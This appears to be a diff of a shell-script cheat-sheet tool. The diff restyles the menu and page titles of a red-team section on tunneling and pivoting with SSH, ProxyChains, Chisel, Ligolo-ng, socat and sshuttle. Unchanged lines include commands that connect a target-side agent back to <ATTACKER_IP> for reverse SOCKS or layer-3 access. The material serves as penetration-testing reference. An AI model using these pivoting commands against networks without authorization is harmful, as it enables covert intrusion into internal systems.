@@ -5,14 +5,14 @@ red_tunneling() {
     while true; do
         local c
         c=$(dialog --backtitle "$(backtitle)" \
-            --title "  🕳️  RED — Tunneling & Pivoting  " \
-            --menu "\n  Pivoting & Proxy Techniques:\n" 18 65 6 \
-            "1" "  🔐  SSH Tunneling" \
-            "2" "  🔗  ProxyChains" \
-            "3" "  🪄  Chisel — Fast TCP/UDP tunnel" \
-            "4" "  🦎  Ligolo-ng — Layer 3 tunneling" \
-            "5" "  🔌  Socat — Socket relay" \
-            "6" "  🚀  SSHuttle — VPN over SSH" \
+            --title " Red team: tunneling and pivoting " \
+            --menu "\n  Choose one:\n" 18 65 6 \
+            "1" "SSH tunneling" \
+            "2" "ProxyChains" \
+            "3" "Chisel: fast TCP/UDP tunnel" \
+            "4" "Ligolo-ng: layer 3 tunneling" \
+            "5" "socat: socket relay" \
+            "6" "sshuttle: VPN over SSH" \
             3>&1 1>&2 2>&3) || return 0
         case "$c" in
             1) _red_ssh_tunnel ;;
@@ -25,17 +25,15 @@ red_tunneling() {
     done
 }
 
-_red_ssh_tunnel() { show_page "SSH Tunneling" \
-"═══════════════════════════════════════════════════════════════
-  SSH Tunneling                                        [RED]
-═══════════════════════════════════════════════════════════════
+_red_ssh_tunnel() { show_page "SSH tunneling" \
+"  SSH tunneling
 
   ENABLE ON SERVER (sshd_config)
     AllowTcpForwarding Yes
     GatewayPorts Yes
     (service sshd restart)
 
-  LOCAL TUNNEL (forward local port → remote)
+  LOCAL TUNNEL (a local port to a remote one)
     # Access remote 192.168.1.5:3306 via localhost:3306
     ssh -L 3306:192.168.1.5:3306 <USER>@<JUMP_HOST>
 
@@ -68,9 +66,7 @@ _red_ssh_tunnel() { show_page "SSH Tunneling" \
       -L 3306:192.168.1.5:3306 <USER>@<JUMP_HOST>"; }
 
 _red_proxychains() { show_page "ProxyChains" \
-"═══════════════════════════════════════════════════════════════
-  ProxyChains                                          [RED]
-═══════════════════════════════════════════════════════════════
+"  ProxyChains
 
   INSTALL
     # apt-get install proxychains4
@@ -115,10 +111,8 @@ _red_proxychains() { show_page "ProxyChains" \
     - ICMP/UDP won't work through SOCKS (TCP only)
     - For Nmap: use -sT (TCP connect) not -sS (SYN)"; }
 
-_red_chisel() { show_page "Chisel — Fast TCP/UDP Tunneling" \
-"═══════════════════════════════════════════════════════════════
-  Chisel — Fast TCP/UDP Tunneling                      [RED]
-═══════════════════════════════════════════════════════════════
+_red_chisel() { show_page "Chisel: fast TCP/UDP tunneling" \
+"  Chisel: fast TCP/UDP tunneling
 
   INSTALL
     # go install github.com/jpillora/chisel@latest
@@ -157,17 +151,15 @@ _red_chisel() { show_page "Chisel — Fast TCP/UDP Tunneling" \
     chisel server -p 8888 --auth user:pass --reverse
     chisel client --auth user:pass <ATTACKER_IP>:8888 R:socks"; }
 
-_red_ligolo() { show_page "Ligolo-ng — Layer 3 Tunneling" \
-"═══════════════════════════════════════════════════════════════
-  Ligolo-ng — Layer 3 Tunneling                        [RED]
-═══════════════════════════════════════════════════════════════
+_red_ligolo() { show_page "Ligolo-ng: layer 3 tunneling" \
+"  Ligolo-ng: layer 3 tunneling
 
   WHAT IS IT?
     Ligolo-ng creates a TUN interface on attacker's machine.
     Traffic routed to the interface goes through the agent.
     Full layer-3 access (ICMP, UDP, TCP) to internal network.
 
-  SETUP — Attacker (proxy)
+  SETUP: Attacker (proxy)
     # Create TUN interface
     sudo ip tuntap add user \$(whoami) mode tun ligolo
     sudo ip link set ligolo up
@@ -175,7 +167,7 @@ _red_ligolo() { show_page "Ligolo-ng — Layer 3 Tunneling" \
     # Start proxy server
     ./proxy -selfcert -laddr 0.0.0.0:11601
 
-  SETUP — Target (agent)
+  SETUP: Target (agent)
     # Windows
     agent.exe -connect <ATTACKER_IP>:11601 -ignore-cert
 
@@ -196,10 +188,8 @@ _red_ligolo() { show_page "Ligolo-ng — Layer 3 Tunneling" \
     curl http://192.168.1.5/
     ssh user@192.168.1.10"; }
 
-_red_socat() { show_page "Socat — Socket Relay" \
-"═══════════════════════════════════════════════════════════════
-  Socat — Socket Relay                                 [RED]
-═══════════════════════════════════════════════════════════════
+_red_socat() { show_page "socat: socket relay" \
+"  socat: socket relay
 
   BASIC TCP RELAY
     # Forward all traffic on port 8080 to 192.168.1.5:80
@@ -239,10 +229,8 @@ _red_socat() { show_page "Socat — Socket Relay" \
     socat TCP-LISTEN:3389,fork \\
       TCP:192.168.1.5:3389 &"; }
 
-_red_sshuttle() { show_page "SSHuttle — VPN over SSH" \
-"═══════════════════════════════════════════════════════════════
-  SSHuttle — VPN over SSH                              [RED]
-═══════════════════════════════════════════════════════════════
+_red_sshuttle() { show_page "sshuttle: VPN over SSH" \
+"  sshuttle: VPN over SSH
 
   WHAT IS IT?
     SSHuttle creates a VPN-like tunnel over SSH.
